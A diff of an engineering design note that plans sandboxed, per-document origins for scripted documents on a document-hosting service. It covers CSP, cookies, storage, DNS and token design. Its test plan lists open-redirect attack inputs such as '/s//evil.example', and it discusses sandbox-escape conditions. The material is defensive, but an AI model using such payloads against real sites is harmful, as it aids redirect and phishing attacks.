@@ -1,130 +1,170 @@
-<h1>Separate content domain (+ scripted documents) — design note</h1>
-<p><strong>Status:</strong> <strong>deferred — post-V1 (refreshed 2026-12 for pickup).</strong> Not built yet;
-this is the plan of record for when it ships. The motivating feature is
-<strong>scripted (JS) documents</strong>, and the separate content domain is the security
-prerequisite for them (§1). Within the Interoperable Context initiative,
+<h1>Separate content domain (+ per-document origins &amp; scripted documents) — design note</h1>
+<p><strong>Status:</strong> <strong>deferred — post-V1 (refreshed 2026-12 for pickup, Round 3: per-document origins).</strong>
+Not built yet; this is the plan of record for when it ships. The motivating
+feature is <strong>scripted (JS) documents</strong>, and <strong>per-document origins on a separate
+registrable content domain (<code>&lt;docid&gt;.slopcafe.tech</code>)</strong> are the security and
+storage architecture for them (§1). Within the Interoperable Context initiative,
 scripted documents close the gap against the labs' native artifact and site
-features.</p>
-<p>The whole matter — domain split <em>and</em> JS support — ships as one coherent
-capability: the split buys nothing a user notices until scripts turn on, though
-it can be landed incrementally behind the <code>CONTENT_ORIGIN</code> /
-<code>ALLOW_DOCUMENT_SCRIPTS</code> config ladder (§5). Two constraints are <strong>locked</strong> and
-shape the whole design:</p>
+features — including stateful interactive tools (such as a game damage
+calculator) that persist small user state in <code>localStorage</code> or <code>IndexedDB</code> and
+recover it on the next visit.</p>
+<p>The whole matter — domain split with per-document origins <em>and</em> JS support —
+ships as one coherent capability: the split buys nothing a user notices until
+scripts turn on, though it lands incrementally behind the <code>CONTENT_ORIGIN</code> /
+<code>ALLOW_DOCUMENT_SCRIPTS</code> config ladder (§5). Three constraints are <strong>locked</strong>
+and shape the whole design:</p>
 <ol>
 <li><strong>Single-domain must stay a supported deployment.</strong> A deployer who wants one
-origin changes nothing; two-domain is opt-in and is <em>required only</em> for JS
-(§5). Static-only single-domain is the safe default and stays byte-identical
-to today.</li>
+origin changes nothing; multi-origin content serving is opt-in and is
+<em>required only</em> for JS (§5). Static-only single-domain is the safe default and
+stays byte-identical to today.</li>
 <li><strong>Scripted documents must NOT be forced-public.</strong> Private docs are scriptable
 from day one of this feature. This is the constraint that pulls the
 <strong>content-origin capability token</strong> (§6) into the core design rather than a
 follow-up — without it, the cookie boundary would make "private + scripted"
 impossible and JS would be a public-only tier, which we explicitly reject.
-<em>(Whether to relax or stage this constraint for v1 is flagged under open
+<em>(Whether to stage private-only vs. both on day one is noted under open
 decisions below.)</em></li>
+<li><strong>Every document's content is served from its own stable origin,
+<code>&lt;docid&gt;.slopcafe.tech</code>.</strong> Per-document origins are the <strong>plan of record</strong>,
+not an optional follow-up. Giving each document its own unguessable subdomain
+on a separate registrable domain is what makes <code>sandbox="allow-scripts allow-same-origin"</code> safe — unlocking per-document <code>localStorage</code> and
+<code>IndexedDB</code> for stateful scripted tools while isolating every document from
+<code>slopcafe.com</code> and from every other document (§1, §4, §9–§10).</li>
 </ol>
 <p>This note follows the shape of <a href="/docs/vector-search-design" rel="noopener noreferrer" target="_blank"><code>vector-search-design.md</code></a>:
-problem → decisions → mechanics → threat model → deferred. It builds on the
-three-plane reframing in <strong>GitHub issue #26</strong> and promotes the "single separate
-content domain … the planned next layer" already named in
-<a href="/docs/spec-solo" rel="noopener noreferrer" target="_blank"><code>agent-knowledge-host-spec-SOLO-v1.md</code></a> §5.</p>
-<p>Throughout, the worked example uses <code>slopcafe.com</code> as the <strong>app origin</strong> and the
-registered <code>slopcafe.tech</code> as the <strong>content origin</strong>.</p>
+problem → decisions → mechanics → storage &amp; cookies → DNS/TLS → threat model →
+deferred. It builds on the three-plane reframing in <strong>GitHub issue #26</strong>, adopts
+the per-document origin architecture of
+<a href="/docs/spec-platform" rel="noopener noreferrer" target="_blank"><code>agent-knowledge-host-spec-PLATFORM-v2.md</code></a>
+§7.1 (cross-referenced in §16), and supersedes the earlier flat-domain
+assumption in <a href="/docs/spec-solo" rel="noopener noreferrer" target="_blank"><code>agent-knowledge-host-spec-SOLO-v1.md</code></a>
+§0/§5/§7 when built.</p>
+<p>Throughout, the worked example uses <code>slopcafe.com</code> as the <strong>app origin</strong> and
+<code>*.slopcafe.tech</code> as the <strong>per-document content origins</strong>, where <code>&lt;docid&gt;</code> is
+the deterministic, DNS-safe encoding of the document's unguessable 128-bit
+<code>public_id</code> (§4).</p>
 <hr>
 <h2>Status 2026-12</h2>
 <p>Audited against <code>main</code> (<code>99b87e2</code>, 21 migrations, sanitizer <code>ammonia-v1.8</code>) as
-Kyle picks this back up with the newly registered <code>slopcafe.tech</code> content
-origin.</p>
-<h3>What is still accurate</h3>
+Kyle picks this back up with the newly registered <code>slopcafe.tech</code> content domain
+and adopts <strong>per-document origins (<code>&lt;docid&gt;.slopcafe.tech</code>)</strong> as the plan of
+record (QL-871).</p>
+<h3>Key architectural decisions in this refresh</h3>
 <ul>
-<li><strong>One Worker, two custom domains</strong> — origin isolation comes from the browser
-hostname (<code>slopcafe.tech</code> ≠ <code>slopcafe.com</code>), sharing D1 (<code>META</code>) and R2
-(<code>DOCS</code>) (§4).</li>
-<li><strong><code>.tech</code> fits all domain/DNS/cookie assumptions</strong> — <code>.tech</code> is an ICANN gTLD
-on the Public Suffix List, so <code>slopcafe.tech</code> and <code>slopcafe.com</code> are distinct
-registrable domains (cross-site; host-only <code>SameSite=Lax</code> cookies cannot
-cross), and flat apex hosting works via Cloudflare Custom Domains with no
-wildcard DNS or per-doc subdomains (§10–§11).</li>
-<li><strong>Config ladder &amp; capability token</strong> — <code>CONTENT_ORIGIN</code> unset keeps
-single-domain mode byte-identical; <code>ALLOW_DOCUMENT_SCRIPTS</code> stays inert
-without <code>CONTENT_ORIGIN</code>; short-lived HMAC tokens (<code>HMAC_PEPPER</code> +
-<code>CAP_EPOCH</code>) authorize reads on <code>slopcafe.tech</code> after D1 revoke checks (§5–§6).</li>
-<li><strong>Plane-2-only scope</strong> — only browser-framed <code>/raw</code> bytes move to
-<code>slopcafe.tech</code>; plane 1 (API/MCP) and plane 3/4 (chrome/auth/console) stay
-on <code>slopcafe.com</code> (§2).</li>
+<li><strong>Per-document origins (<code>&lt;docid&gt;.slopcafe.tech</code>) are the plan of record:</strong>
+Because Slopcafe's existing <code>public_id</code> (<code>PUBLIC_ID_RE = /^[A-Za-z0-9_-]{22}$/</code>)
+is case-sensitive URL-safe base64 containing uppercase letters, <code>_</code> (illegal
+in DNS/TLS hostnames), and possible leading/trailing <code>-</code>, the subdomain label
+<code>&lt;docid&gt;</code> is a <strong>deterministic, lossless, bijective DNS-safe encoding</strong> of
+<code>public_id</code> — specifically 27 lowercase RFC 4648 base32 characters
+(<code>[a-z2-7]{27}</code>) over all 132 sextet bits (§4). Zero D1 schema migration,
+100% RFC 1123 &amp; wildcard TLS valid, full 128-bit entropy preserved, O(1)
+reversible in host dispatch, and bound strictly to the route's <code>:id</code>.</li>
+<li><strong>One Worker, app Custom Domain + wildcard Workers Route:</strong> Origin isolation
+comes from the browser hostname (<code>&lt;docid&gt;.slopcafe.tech</code> ≠ <code>slopcafe.com</code>,
+and <code>&lt;docA&gt;.slopcafe.tech</code> ≠ <code>&lt;docB&gt;.slopcafe.tech</code>), sharing D1 (<code>META</code>) and
+R2 (<code>DOCS</code>). Because Cloudflare <strong>Workers Custom Domains do not support
+wildcards</strong>, <code>slopcafe.com</code> stays <code>custom_domain = true</code> while
+<code>*.slopcafe.tech/*</code> uses a <strong>Workers Route</strong> backed by a proxied wildcard DNS
+record (<code>AAAA * → 100::</code>, Proxied — supported on all plans including Free)
+and covered automatically by Cloudflare's free <strong>Universal SSL</strong> first-level
+wildcard certificate (§4, §12).</li>
+<li><strong>Scripted sandbox gains <code>allow-same-origin</code> (still no popups in v1):</strong>
+Scripted versions render with <code>sandbox="allow-scripts allow-same-origin"</code> in
+<strong>both</strong> the iframe attribute and the HTTP response CSP <code>sandbox</code> directive
+(§8–§9). Combining <code>allow-scripts</code> + <code>allow-same-origin</code> is safe here <strong>only</strong>
+because <code>&lt;docid&gt;.slopcafe.tech</code> is cross-site from the <code>slopcafe.com</code> embedder
+(preventing <code>window.frameElement</code> / <code>window.parent</code> sandbox escape), unique to
+that single document, and holds zero app credentials. Popups remain off in v1.</li>
+<li><strong>Per-document storage (<code>localStorage</code> / <code>IndexedDB</code>) with documented
+partitioning &amp; Safari caveats:</strong> Storage is per origin (<code>&lt;docid&gt;.slopcafe.tech</code>),
+persists across versions of the same document, persists across restarts when
+framed on Chrome &amp; Firefox (consistent <code>(slopcafe.com, &lt;docid&gt;.slopcafe.tech)</code>
+partition), and has explicit Safari caveats (ephemeral third-party iframe
+storage across Safari quits; 7-day ITP inactivity eviction on first-party
+top-level storage; separate storage buckets between framed and top-level
+views) (§10).</li>
+<li><strong>Parent-domain cookies (<code>Domain=slopcafe.tech</code>) are harmless; PSL deferred:</strong>
+A scripted doc could write a cookie for <code>Domain=slopcafe.tech</code>, which cannot
+cross to <code>slopcafe.com</code>, is never read by the content Worker, and cannot
+affect capability-token auth. Listing <code>slopcafe.tech</code> on the Public Suffix
+List (PSL) is an optional later hardening step (requires ≥2 years remaining
+registration and slow downstream propagation), not required for v1 (§11).</li>
+<li><strong>Static documents also move to <code>&lt;docid&gt;.slopcafe.tech</code> (recommended):</strong>
+Moving <em>all</em> browser-framed <code>/raw</code> documents to <code>&lt;docid&gt;.slopcafe.tech</code> at
+rung 2 gives one uniform framing path, keeps bare <code>slopcafe.tech</code> unrouted or
+<code>404</code>, makes static↔scripted version promotion seamless, and keeps static
+versions strictly opaque-origin and scriptless (<code>sandbox allow-popups allow-popups-to-escape-sandbox</code>, no <code>allow-scripts</code>, no <code>allow-same-origin</code>)
+(§3, §4, §9).</li>
 </ul>
-<h3>What had drifted</h3>
+<h3>Codebase audit findings (preserved from Rounds 1–2)</h3>
 <ul>
-<li><strong>Domain &amp; <code>.tech</code> TLS:</strong> replaced the placeholder domain with <code>slopcafe.tech</code>
-throughout; <code>.tech</code> is not HSTS-preloaded, so <strong>Always Use HTTPS</strong> and HSTS
-with <code>preload</code> eligibility should be enabled on the <code>slopcafe.tech</code> Cloudflare
-zone independently (§11).</li>
-<li><strong>Worker wrapper stack (<code>src/index.ts</code>):</strong> now
-<code>withAudit(wrapWithOAuth(withCors(withHeadSupport(innerHandler))))</code>. Hostname
-dispatch must sit <strong>outside <code>wrapWithOAuth</code> and <code>withCors</code></strong> (sharing
-<code>withHeadSupport</code>) so <code>slopcafe.tech</code> never serves <code>/mcp</code>, <code>/token</code>,
-<code>/register</code>, <code>/.well-known/oauth-*</code>, or CORS preflights — and in two-domain
-mode must <strong>exact-match</strong> <code>APP_ORIGIN</code> and <code>CONTENT_ORIGIN</code> hosts, returning
-opaque <code>404</code> for every other host including <code>*.workers.dev</code> and preview URLs
-(§4, §11).</li>
+<li><strong>Worker wrapper stack (<code>src/index.ts</code>):</strong>
+<code>withAudit(wrapWithOAuth(withCors(withHeadSupport(innerHandler))))</code>.
+<code>withContentOrigin</code> must sit <strong>outside <code>wrapWithOAuth</code> and <code>withCors</code></strong>
+(sharing <code>withHeadSupport</code> on the content branch) so <code>*.slopcafe.tech</code> never
+serves <code>/mcp</code>, <code>/token</code>, <code>/register</code>, <code>/.well-known/oauth-*</code>, or CORS
+preflights — and in multi-origin mode must exact-match <code>APP_ORIGIN</code> host,
+strictly match <code>&lt;docid&gt;.slopcafe.tech</code> (single canonical base32 label), and
+return opaque <code>404</code> for everything else, including bare <code>slopcafe.tech</code>
+(unless an optional bare-apex redirect is configured), multi-level subdomains,
+<code>*.workers.dev</code>, and preview URLs (§4, §12).</li>
 <li><strong>Module layout (#72):</strong> <code>src/serve.ts</code> split into <code>src/serve-policy.ts</code>,
 <code>src/serve-shell.ts</code>, <code>src/serve.ts</code>, and <code>src/serve-retired-slug.ts</code>, plus
 <code>src/served-version.ts</code> (#43); <code>wrangler.toml</code> is gitignored
 (<code>wrangler.toml.example</code> is tracked and ships <code>workers_dev = true</code>); MCP split
 into <code>src/mcp.ts</code>, <code>src/mcp-apps.ts</code>, <code>src/mcp-toolset.ts</code>,
-<code>src/mcp-tools/*.ts</code>, and <code>src/mcp-app-template.html</code> (§12).</li>
-<li><strong>Sandbox &amp; CSP (<code>src/serve-policy.ts</code>):</strong> <code>SANDBOX</code> is now
-<code>"allow-popups allow-popups-to-escape-sandbox"</code> (safe only while
-<code>allow-scripts</code> is off); <code>SHELL_CSP</code> already sets <code>script-src 'self'</code>
-(<code>/shell.js</code>) and <code>frame-src 'self'</code>; <code>RAW_CSP</code> gained <code>&lt;style&gt;</code> support
-(v1.4), inherits <code>connect-src 'none'</code> from <code>default-src 'none'</code>, must emit a
-CSP <code>sandbox</code> directive on <strong>every</strong> content-origin <code>/raw</code> response (so direct
-top-level navigation to <code>slopcafe.tech</code> stays opaque-origin), and on scripted
-versions adds explicit <code>script-src</code>, <code>connect-src 'none'</code>, <code>webrtc 'block'</code>
-where supported, drops <code>'self'</code> from <code>img-src</code>/<code>font-src</code>, and uses
-<code>sandbox allow-scripts</code> only (no popups in v1), paired with
-<code>Cross-Origin-Opener-Policy: same-origin</code> on app-origin HTML (§8–§9).</li>
+<code>src/mcp-tools/*.ts</code>, and <code>src/mcp-app-template.html</code> (§13).</li>
 <li><strong>Per-version script profile:</strong> because <code>H</code> is sanitized at write time per
 version (<code>src/document-write.ts</code>), <code>published_ver</code> and <code>current_ver</code> can
 differ, and both <code>POST /admin/restore</code> (<code>src/backup.ts</code>) and the identical-write
 no-op collapse key on the write-time sanitize step, the script profile belongs
 on <code>versions</code> (like <code>source_format</code>), not <code>documents</code>, with its own
-<code>sanitizer_v</code> stamp and included in the no-op collapse key (§9–§10).</li>
+<code>sanitizer_v</code> stamp and included in the no-op collapse key (§9, §11).</li>
 <li><strong>Routes, #43 pinning &amp; relative links:</strong> four shells embed <code>/raw</code> (<code>/</code> via
 <code>HOMEPAGE_PUBLIC_ID</code>, <code>/d/:id</code>, <code>/s/:slug</code>, <code>/d/:id/v/:n</code>), while bundled
 <code>/docs/*</code> (<code>src/platform-docs.ts</code>) stays static on <code>slopcafe.com</code>; public
 <code>/raw</code> serves <code>published_ver</code> (<code>SERVED_VER_SQL</code>); <code>/d/:id/v/:n/raw</code> is
 operator-only for <em>both</em> public and private docs (so tokens need <code>"live" | "version"</code> scope); and sanitizer v1.6/v1.7 relative <code>/d/</code>, <code>/s/</code>, <code>/docs/</code>
-links require syntactic <code>302</code> redirects on <code>slopcafe.tech</code> → <code>APP_ORIGIN</code> for
-<code>/s/*</code>, <code>/docs</code> / <code>/docs/*</code>, and any <code>/d/*</code> path not ending in <code>/raw</code>
-(§4, §6–§7).</li>
+links require syntactic <code>302</code> redirects on <code>&lt;docid&gt;.slopcafe.tech</code> →
+<code>APP_ORIGIN</code> for <code>/s/*</code>, <code>/docs</code> / <code>/docs/*</code>, and any <code>/d/*</code> path not ending
+in <code>/raw</code> (§4, §6–§7).</li>
 <li><strong>Bearer/CORS, MCP Apps, backup &amp; search:</strong> app-origin Bearer API reads
 (including <code>CORS_ALLOWED_ORIGINS</code> web clients) stay on <code>slopcafe.com</code> while
-blocking uncredentialed/cookie browser <code>/raw</code> renders (§3, §10); MCP Apps
+blocking uncredentialed/cookie browser <code>/raw</code> renders (§3, §11); MCP Apps
 (<code>docs/design/mcp-apps-design.md</code>, <code>view_document</code>) relies on script-free <code>H</code>
 for its shadow-root fallback (<code>on*=</code> handlers execute via <code>innerHTML</code>) and
-needs its guardrail in PR 3 before any door can write scripted versions (§10);
+needs its guardrail in PR 3 before any door can write scripted versions (§11);
 <code>markdown.rs</code> already strips <code>&lt;script&gt;</code> subtrees; <code>src/backup.ts</code> (#9),
 <code>src/advisories.ts</code>, and <code>src/audit.ts</code> (#62) need per-version script profile
-support (§10, §12).</li>
+support (§11, §13).</li>
 </ul>
-<h3>Open decisions for Kyle</h3>
+<h3>Decided (plan of record) vs. open decisions for Kyle</h3>
+<p><strong>Decided:</strong></p>
+<ul>
+<li><strong>Per-document origins (<code>&lt;docid&gt;.slopcafe.tech</code>)</strong> are the plan of record,
+with <code>sandbox="allow-scripts allow-same-origin"</code> (in both iframe attribute and
+HTTP CSP <code>sandbox</code>, no popups in v1) so scripted tools get per-document
+<code>localStorage</code> and <code>IndexedDB</code>.</li>
+</ul>
+<p><strong>Remaining open decisions before implementation begins:</strong></p>
 <ol>
 <li><strong>JS &amp; interactive HTML scope:</strong> inline <code>&lt;script&gt;</code> only (<code>script-src 'unsafe-inline'</code>) vs <code>&lt;script type="module"&gt;</code> / CDN imports /
 <code>wasm-unsafe-eval</code>? Admit <code>&lt;button&gt;</code>, <code>&lt;input&gt;</code>, <code>&lt;select&gt;</code>, <code>&lt;textarea&gt;</code>,
 <code>&lt;canvas&gt;</code>, <code>&lt;dialog&gt;</code> alongside <code>&lt;script&gt;</code>? <strong>Recommendation:</strong> keep
 <code>on*=</code> attributes stripped (require <code>&lt;script&gt;</code> + <code>addEventListener</code>), which
-also defends <code>#doc-fallback</code>'s <code>innerHTML</code> path (§10).</li>
+also defends <code>#doc-fallback</code>'s <code>innerHTML</code> path (§11). Note that client-side
+calculators using <code>&lt;input&gt;</code>/<code>&lt;button&gt;</code> + <code>addEventListener</code> do <strong>not</strong> need
+<code>allow-forms</code> (§9).</li>
 <li><strong>Network &amp; popup policy:</strong> keep <code>connect-src 'none'</code> (blocks
 <code>fetch</code>/XHR/<code>WebSocket</code>/<code>EventSource</code>/<code>sendBeacon</code>, plus <code>webrtc 'block'</code>
 where supported and <code>'self'</code> dropped from <code>img-src</code>/<code>font-src</code> on scripted
-versions — not "zero exfiltration"; see residual channels in §13) vs host
-allowlist vs <code>connect-src https:</code>? <strong>Recommendation for popups in v1:</strong>
-scripted frames get <strong><code>sandbox="allow-scripts"</code> only</strong> (dropping
-<code>allow-popups</code> and <code>allow-popups-to-escape-sandbox</code>), paired with CSP
-<code>sandbox allow-scripts</code>, a visible "Scripted document" marker in the shell
-chrome, and <code>Cross-Origin-Opener-Policy: same-origin</code> on app-origin HTML
-(§8–§9).</li>
+versions — not "zero exfiltration"; see residual channels in §14) vs host
+allowlist vs <code>connect-src https:</code>? <strong>Locked for v1 popups:</strong> scripted frames
+omit <code>allow-popups</code> and <code>allow-popups-to-escape-sandbox</code>, paired with a
+visible "Scripted document" marker in the shell chrome and
+<code>Cross-Origin-Opener-Policy: same-origin</code> on app-origin HTML (§8–§9).</li>
 <li><strong>Public vs private &amp; opt-in authority:</strong> enable scripted docs for both
 private and public documents from day one (locked constraint #2) or stage
 private-only first? <strong>Recommendation for v1 opt-in authority:</strong>
@@ -135,76 +175,98 @@ script profile <strong>per version</strong> on <code>versions</code> (like <code
 sandbox/CSP from the served version's profile, include it in the
 identical-write collapse key, and treat changing it as a content write (§9)
 — rather than a mutable document-level flag.</li>
-<li><strong>Top-level access to content-origin <code>/raw</code>:</strong> every content-origin <code>/raw</code>
-response <strong>requires</strong> a CSP <code>sandbox</code> directive regardless (so direct
-top-level navigation still runs in an opaque origin, §8). Open choice: keep
-tokenless public <code>/raw</code> directly navigable (sandboxed) on <code>slopcafe.tech</code>, or
-also return opaque <code>404</code> when <code>Sec-Fetch-Dest</code> is present and not <code>iframe</code>
-(making the app-origin shell the sole browser entry point).</li>
+<li><strong>Top-level <code>/raw</code> access &amp; standalone shell UX:</strong> Every content-origin
+<code>/raw</code> response carries an HTTP CSP <code>sandbox</code> directive (<code>sandbox allow-scripts allow-same-origin</code> for scripted; <code>sandbox allow-popups allow-popups-to-escape-sandbox</code> for static), so top-level navigation to
+<code>https://&lt;docid&gt;.slopcafe.tech/d/:id/raw</code> is already origin-isolated and
+sandboxed (§8). <strong>Recommendation:</strong> <strong>allow</strong> top-level navigation (do NOT
+block via <code>Sec-Fetch-Dest !== "iframe"</code>), because opening a scripted tool
+top-level is the only way to get storage that survives browser restarts on
+Safari (§10). Open UX choice: add an explicit "Open standalone" link in the
+shell chrome for scripted docs (noting framed and standalone use separate
+storage partitions), or leave standalone access as direct URL only?</li>
+<li><strong>Static documents at rung 2:</strong> <strong>Recommendation:</strong> move <strong>all</strong>
+browser-framed <code>/raw</code> bytes (static + scripted) to <code>&lt;docid&gt;.slopcafe.tech</code>
+at rung 2 (keeping static versions opaque-origin and scriptless — uniform
+framing path, seamless static↔scripted promotion, single wildcard route,
+app-origin <code>/raw</code> becomes Bearer-only; de-risk PR 2 by shipping with
+<code>CONTENT_ORIGIN</code> unset first), rather than moving only scripted versions.</li>
+<li><strong>Bare <code>slopcafe.tech</code> apex policy:</strong> <strong>Recommendation:</strong> return opaque <code>404</code>
+(and don't even bind a bare-apex Worker route unless desired) — or add an
+optional Cloudflare edge <code>302</code> redirect <code>slopcafe.tech</code> → <code>https://slopcafe.com</code>
+if visitors typing the bare content domain should land on the app (§4, §12).</li>
 <li><strong>JS-generated content in <code>/text</code>, search, Vectorize &amp; packs:</strong> scripted
 versions whose visible body is constructed by JS will yield empty/sparse text
 from <code>htmlToMarkdown</code> (<code>/text</code>, FTS5, Vectorize embeddings, context packs).
 Accept that (with authoring guidance to include static semantic markup /
 title / description), or require a non-empty static fallback body?</li>
-<li><strong>Static docs at rung 2 vs scripted-only split:</strong> move <strong>all</strong> browser-framed
-<code>/raw</code> bytes (static + scripted) to <code>slopcafe.tech</code> at rung 2 (recommended:
-uniform origin boundary, single framing path, app-origin <code>/raw</code> becomes
-Bearer-only; de-risk PR 2 by shipping with <code>CONTENT_ORIGIN</code> unset first), or
-move only scripted versions to <code>slopcafe.tech</code> (smaller PR 2 blast radius, at
-the cost of dual framing paths and keeping cookie-authenticated <code>/raw</code> on
-<code>slopcafe.com</code>).</li>
 <li><strong>MCP Apps (<code>view_document</code>) handling:</strong> degrade scripted versions to a
 metadata card ("Open on the web") or serve a static-sanitized fallback
 preview (never injecting script-bearing HTML into <code>#doc-fallback</code>)?</li>
-<li><strong>Relative on-platform links on <code>slopcafe.tech</code>:</strong> confirm syntactic <code>302</code>
-redirects for <code>/s/*</code>, <code>/docs</code> / <code>/docs/*</code>, and any <code>/d/*</code> path not ending in
-<code>/raw</code> → <code>APP_ORIGIN</code> (recommended; keeps R2 bytes origin-agnostic while
-preserving <code>/d/&lt;id&gt;/v/&lt;n&gt;</code>, <code>/manage</code>, and <code>/text</code> links).</li>
-<li><strong>Unknown-host policy &amp; <code>slopcafe.tech</code> zone controls:</strong> confirm exact-host
-matching with opaque <code>404</code> for any host other than <code>APP_ORIGIN</code> or
-<code>CONTENT_ORIGIN</code> (<code>workers_dev = false</code> and <code>preview_urls = false</code>), and
-decide what Cloudflare WAF / rate-limiting rules to provision on the new
-<code>slopcafe.tech</code> zone (§11).</li>
+<li><strong>Relative on-platform links on <code>&lt;docid&gt;.slopcafe.tech</code>:</strong> confirm syntactic
+<code>302</code> redirects for <code>/s/*</code>, <code>/docs</code> / <code>/docs/*</code>, and any <code>/d/*</code> path not
+ending in <code>/raw</code> → <code>APP_ORIGIN</code> (recommended; keeps R2 bytes origin-agnostic
+while preserving <code>/d/&lt;id&gt;/v/&lt;n&gt;</code>, <code>/manage</code>, and <code>/text</code> links).</li>
+<li><strong><code>slopcafe.tech</code> zone WAF &amp; rate-limiting:</strong> confirm exact-host / strict
+<code>&lt;docid&gt;.slopcafe.tech</code> dispatch with opaque <code>404</code> for every other host
+(<code>workers_dev = false</code> and <code>preview_urls = false</code>), and decide what
+Cloudflare WAF / rate-limiting rules to provision on the <code>slopcafe.tech</code>
+zone (§12).</li>
 </ol>
 <h3>Proposed implementation plan (PR-sized slices)</h3>
 <ol>
-<li><strong>PR 1 — Config readers &amp; pure capability-token core</strong> (<code>src/content-origin.ts</code>,
-<code>src/content-cap.ts</code>, <code>src/env.ts</code>, <code>wrangler.toml.example</code>): fail-safe
-config ladder helpers + pure scoped <code>mintContentCap</code> / <code>verifyContentCap</code>
-(<code>pv: 1</code>, <code>s: "live" | "version"</code>, <code>HMAC_PEPPER</code> + <code>CAP_EPOCH</code>, fail-closed
-if pepper unset).
-<em>Tests:</em> <code>test/content-cap.test.mjs</code> (round-trip, expiry, tamper, scope/doc/
-version mismatch, epoch/pepper rotation, empty pepper, config ladder).</li>
-<li><strong>PR 2 — Outermost hostname dispatch &amp; two-domain static serving</strong>
+<li><strong>PR 1 — Config readers, DNS-label bijection &amp; pure capability-token core</strong>
+(<code>src/content-origin.ts</code>, <code>src/content-cap.ts</code>, <code>src/env.ts</code>,
+<code>wrangler.toml.example</code>): fail-safe config ladder helpers; deterministic
+lossless bijection <code>encodeDocOriginLabel(publicId)</code> /
+<code>decodeDocOriginLabel(label)</code> (22-char base64url ↔ 27-char lowercase base32
+<code>[a-z2-7]{27}</code>), <code>docOrigin(env, publicId)</code>, <code>parseContentHost(host, env)</code>;
+and pure scoped <code>mintContentCap</code> / <code>verifyContentCap</code> (<code>pv: 1</code>,
+<code>s: "live" | "version"</code>, <code>HMAC_PEPPER</code> + <code>CAP_EPOCH</code>, fail-closed if pepper
+unset).
+<em>Tests:</em> <code>test/content-cap.test.mjs</code> and <code>test/content-origin.test.mjs</code>
+(bijection round-trip across the entire <code>PUBLIC_ID_RE</code> alphabet including
+uppercase, <code>_</code>, leading/trailing <code>-</code>; non-zero trailing pad bits rejected;
+invalid label chars/lengths rejected; <code>parseContentHost</code> accepts strict
+<code>&lt;27-char-base32&gt;.&lt;content-host&gt;</code> and rejects bare <code>slopcafe.tech</code>,
+multi-level <code>a.b.slopcafe.tech</code>, <code>www.slopcafe.tech</code>, uppercase/trailing-dot,
+and unknown hosts; token round-trip, expiry, tamper, scope/doc/version
+mismatch, epoch/pepper rotation, empty pepper, config ladder).</li>
+<li><strong>PR 2 — Outermost host dispatch &amp; per-document static serving</strong>
 (<code>src/index.ts</code>, <code>src/serve-policy.ts</code>, <code>src/serve-shell.ts</code>, <code>src/serve.ts</code>):
 <code>withContentOrigin</code> outside <code>wrapWithOAuth</code> + <code>withCors</code> (with
-<code>withHeadSupport</code>), exact-matching <code>APP_ORIGIN</code> host and <code>CONTENT_ORIGIN</code>
-host with opaque <code>404</code> for every other host (including <code>*.workers.dev</code> and
-preview URLs); content routes with CSP <code>sandbox</code> directive on every
-content-origin <code>/raw</code> response + syntactic <code>302</code> link redirects (<code>/s/*</code>,
-<code>/docs</code>, <code>/docs/*</code>, and <code>/d/*</code> not ending in <code>/raw</code>, origin-validated) +
-opaque <code>404</code> catch-all; all four shells wired to <code>CONTENT_ORIGIN</code> + dynamic
-CSP; app-origin <code>/raw</code> restricted to Bearer-only in two-domain mode; <code>/healthz</code>
-status block.
+<code>withHeadSupport</code>), exact-matching <code>APP_ORIGIN</code> host, strictly matching
+<code>&lt;docid&gt;.slopcafe.tech</code> for <code>contentHandler</code>, and returning opaque <code>404</code> for
+every other host (including bare <code>slopcafe.tech</code>, multi-level subdomains,
+<code>*.workers.dev</code>, and preview URLs); mandatory <code>hostPublicId === pathPublicId</code>
+check before D1 on <code>/d/:id/raw</code> and <code>/d/:id/v/:n/raw</code>; static content-origin
+<code>/raw</code> responses emitting CSP <code>sandbox allow-popups allow-popups-to-escape-sandbox</code>
+(opaque origin, scriptless); syntactic <code>302</code> link redirects (<code>/s/*</code>, <code>/docs</code>,
+<code>/docs/*</code>, and <code>/d/*</code> not ending in <code>/raw</code>, origin-validated); all four
+shells wired to <code>https://&lt;docid&gt;.slopcafe.tech/d/:id/raw</code> with exact per-doc
+<code>frame-src https://&lt;docid&gt;.slopcafe.tech</code> in <code>SHELL_CSP</code>; app-origin <code>/raw</code>
+restricted to Bearer-only in multi-origin mode; <code>/healthz</code> status block;
+wildcard route commented example in <code>wrangler.toml.example</code>.
 <em>Rollout note:</em> PR 2 is the highest-risk slice (it re-routes all traffic and
-makes app-origin <code>/raw</code> Bearer-only in two-domain mode). <strong>Ship PR 2 with
+makes app-origin <code>/raw</code> Bearer-only in multi-origin mode). <strong>Ship PR 2 with
 <code>CONTENT_ORIGIN</code> unset in production first</strong> to prove zero regression in
 single-domain pass-through mode, then enable <code>CONTENT_ORIGIN</code> on staging
-before production.
-<em>Tests:</em> unit tests for CSP builders (including CSP <code>sandbox</code> directive),
-exact-host dispatch isolation (content host never emits <code>Set-Cookie</code> and
-ignores <code>Cookie</code>/<code>Authorization</code>; <code>/mcp</code>, <code>/register</code>, <code>/token</code>,
-<code>/authorize</code>, <code>/login</code>, <code>/admin/*</code>, <code>/openapi.json</code>, <code>/healthz</code>,
-<code>/.well-known/*</code>, and <code>OPTIONS</code> all <code>404</code> on content host; unknown hosts
-including <code>*.workers.dev</code> and preview URLs <code>404</code>; <code>Host</code> case, default/custom
-port, and trailing-dot variants), and redirect safety (targets cannot leave
-<code>APP_ORIGIN</code>: <code>/s//evil.example</code>, <code>/d//evil.example</code>, backslashes; <code>/d/&lt;id&gt;/v/&lt;n&gt;</code>,
-<code>/manage</code>, <code>/text</code> redirect while <code>/d/*/raw</code> does not);
+with the proxied wildcard DNS + Workers Route before production.
+<em>Tests:</em> unit tests for per-doc CSP builders (exact <code>frame-src</code>, CSP
+<code>sandbox</code> directive), host dispatch isolation (content host never emits
+<code>Set-Cookie</code> and ignores <code>Cookie</code>/<code>Authorization</code>; cross-document host/path
+mismatch <code>&lt;docA&gt;.slopcafe.tech/d/&lt;docB&gt;/raw</code> → opaque <code>404</code> before D1; bare
+<code>slopcafe.tech</code>, <code>www.slopcafe.tech</code>, <code>a.b.slopcafe.tech</code>, <code>*.workers.dev</code>,
+and preview URLs all <code>404</code>; <code>/mcp</code>, <code>/register</code>, <code>/token</code>, <code>/authorize</code>,
+<code>/login</code>, <code>/admin/*</code>, <code>/openapi.json</code>, <code>/healthz</code>, <code>/.well-known/*</code>, and
+<code>OPTIONS</code> all <code>404</code> on content hosts; <code>Host</code> case, default/custom port, and
+trailing-dot variants), and redirect safety (targets cannot leave
